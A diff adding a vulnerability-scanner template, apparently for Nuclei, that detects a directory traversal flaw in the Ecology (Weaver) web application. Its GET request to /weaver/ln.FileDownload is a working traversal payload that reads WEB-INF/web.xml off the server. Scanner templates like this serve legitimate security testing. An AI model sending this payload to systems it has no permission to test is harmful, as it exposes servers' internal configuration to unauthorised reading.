@@ -1,0 +1,28 @@
+id: ecology-filedownload-directory-traversal
+name: Ecology - Local File Inclusion
+author: princechaddha
+severity: high
+description: Ecology is vulnerable to local file inclusion.
+tags:
+- ecology
+- lfi
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-23
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /weaver/ln.FileDownload?fpath=../ecology/WEB-INF/web.xml
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - <url-pattern>/weaver/
